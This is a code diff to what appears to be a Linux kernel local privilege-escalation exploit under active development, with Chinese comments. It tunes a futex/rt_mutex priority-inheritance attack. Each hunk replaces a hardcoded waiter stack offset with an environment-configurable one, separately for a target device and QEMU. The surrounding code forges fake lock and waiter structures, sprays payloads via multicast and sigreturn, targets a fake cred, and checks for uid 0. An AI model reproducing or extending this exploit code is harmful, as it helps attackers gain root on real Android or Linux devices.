@@ -1539,6 +1539,7 @@ static void pin_cpu(int cpu)
 }
 
 static volatile uint64_t g_stack_base;
+static unsigned long g_waiter_off = 0x3ce0UL;   /* ★A596: waiter 相对栈基偏移（设备 0x3ce0 / QEMU 0x3c38） */
 static volatile uint64_t g_cred_addr;   /* A239: fake cred carrier address */
 /* ★A195: 时间埋点（CLOCK_MONOTONIC 毫秒），用于定位 W 进 futex → RQ1 的真实间隔 */
 static volatile unsigned long long g_t0_ms, g_t_wq;
@@ -1915,7 +1916,7 @@ static void stamp_waiter(void)
         uint64_t lk = getenv("G12_FX1_LK_OFF") ? bits + (uint64_t)strtoull(getenv("G12_FX1_LK_OFF"), NULL, 0)
                                                : bits + 0xc0;
         if (getenv("G12_FX1_XMC")) {   /* ★A432/A434: 组合载体 —— MCAST 先写假节点 X（waiter-0x50），pselect 随后覆盖 family */
-            xmc_spray((uint64_t)g_stack_base + 0x3ce0ULL - 0x50ULL, lk);
+            xmc_spray((uint64_t)g_stack_base + g_waiter_off - 0x50ULL, lk);
             { char _b[80]; snprintf(_b, sizeof _b, "xmc mreq=%d ret=%d errno=%d", g_xmc_mreq, g_xmc_ret, g_xmc_errno); mark(_b); }
         }
         uint64_t target = 0;
@@ -1951,7 +1952,7 @@ static void stamp_waiter(void)
          *   X = bits+0x80 落在 res_in 区；X->lock = *(X+0x38) = *(bits+0xb8) = res_out[0x18] = fs[0x40] = lk ✓
          *   ⇒ rt_mutex_top_waiter(假锁) 恒返回 X 且 X->lock == 假锁 ⇒ BUG_ON 永不触发 */
         *(uint64_t *)(fs + 0x68) = getenv("G12_FX1_L0") ? 0
-                                  : (getenv("G12_FX1_XMC") ? ((uint64_t)g_stack_base + 0x3ce0ULL - 0x50ULL)
+                                  : (getenv("G12_FX1_XMC") ? ((uint64_t)g_stack_base + g_waiter_off - 0x50ULL)
                                   : (getenv("G12_FX1_X") ? (bits + 0x80) : waiter));
         /* ★A307: owner 若为 0，链在 [8]/[9] 就返回（很多轮因此没走到 erase）；
          * 设成 &init_task（pi_blocked_on==0）⇒ 走完 [10]-[12] 后 next_lock==NULL 干净退出 */
@@ -2331,12 +2332,12 @@ static void stamp_waiter(void)
     *(uint64_t *)(buf + STAMP_OFF(0x20))    = g_task;
     }
     if (getenv("G12_LM2")) {   /* \u2605A219: \u5047\u9501\u5728 buf+0xd0 \u65f6\uff0cleftmost@lk+0x18 = buf+0xe8 = STAMP_OFF(0x68) */
-        *(uint64_t *)(buf + STAMP_OFF(0x68)) = g_stack_base + 0x3ce0UL;
+        *(uint64_t *)(buf + STAMP_OFF(0x68)) = g_stack_base + g_waiter_off;
     }
     if (getenv("G12_LM_SELF")) {  /* \u2605A215: \u5047\u9501\u653e\u5728\u7f13\u51b2\u8d77\u70b9(G12_FLOCK_SB=0x3c60) \u65f6\uff0c
                                    * leftmost(\u5373 buf+0x18) \u5199\u6210 &waiter->tree_entry
                                    * \u21d2 [9] \u91cc prerequeue_top_waiter == top_waiter \u21d2 **\u8df3\u8fc7 wake_up_process** */
-        *(uint64_t *)(buf + 0x18) = g_stack_base + 0x3ce0UL;
+        *(uint64_t *)(buf + 0x18) = g_stack_base + g_waiter_off;
         *(uint64_t *)(buf + 0x10) = 0;   /* lk+0x10 = waiters.rb_root  */
         *(uint64_t *)(buf + 0x20) = 0;   /* lk+0x20 = owner            */
     }
@@ -2752,7 +2753,7 @@ static void stamp_waiter(void)
              * leftmost->lock == lock（waiter+0x38 已是 lk ✓）且 leftmost->task 可唤醒
              * （waiter+0x30 = g_task ✓）⇒ 走 +0x820 wake_up_process → +0x828 unlock_irq → 干净返回。 */
             *(uint64_t *)(buf + 0x40) = getenv("G12_LM_WAITER")
-                ? (g_stack_base + 0x3ce0UL) : 0;   /* lk+0x18 rb_leftmost */
+                ? (g_stack_base + g_waiter_off) : 0;   /* lk+0x18 rb_leftmost */
             *(uint64_t *)(buf + 0x48) = getenv("G12_OWNER_TASK")
                 ? (uint64_t)g_task : 0;        /* lk+0x20 owner（★A587: 可设成合法 task 让唤醒路径通过） */
             *(uint64_t *)(buf + 0x80) = _proto; /* waiter.pc = 写入值 */
@@ -3237,7 +3238,7 @@ static void *w_thr(void *a)
           e=getenv("G12_SIG_PRIO"); if(e&&e[0]) g_sig_payload[11]=strtoull(e,NULL,0);
           if (getenv("G12_SIG_CLEAN1")) {   /* A252: sigreturn 喷涂装 CLEAN1（无字段校验）
                                              * waiter = g_stack_base+0x3ce0; word w -> payload[w+3] */
-              unsigned long _wa = g_stack_base + 0x3ce0UL;
+              unsigned long _wa = g_stack_base + g_waiter_off;
               unsigned long _lk = _wa + 0x50UL;
               unsigned long _X  = _wa + 0xa0UL;
               if (!getenv("G12_SIG_PC"))    g_sig_payload[3] = g_pc;      /* \u9ed8\u8ba4\u7528 run_stage \u7684 pc\uff08\u5df2\u5e26 slide\uff09 */
@@ -3894,7 +3895,8 @@ static int run_stage(uint64_t pc, uint64_t right)
             { int _u0 = (int)syscall(SYS_getuid);
               if (g_ev) { g_ev[2] = 0x47530000u | ((unsigned)_u0 & 0xffffu); g_ev[3] = 0x4d41494eu; __sync_synchronize(); }
               if (_u0 == 0) {
-                  if (getenv("G12_MMAP_EV")) {
+                  if (getenv("G12_WAITER_OFF")) g_waiter_off = strtoul(getenv("G12_WAITER_OFF"), NULL, 0);
+    if (getenv("G12_MMAP_EV")) {
                       for (;;) { long _k2; for (_k2 = 0; _k2 < 2000000; _k2++) __asm__ __volatile__("yield" ::: "memory"); }
                   }
               }
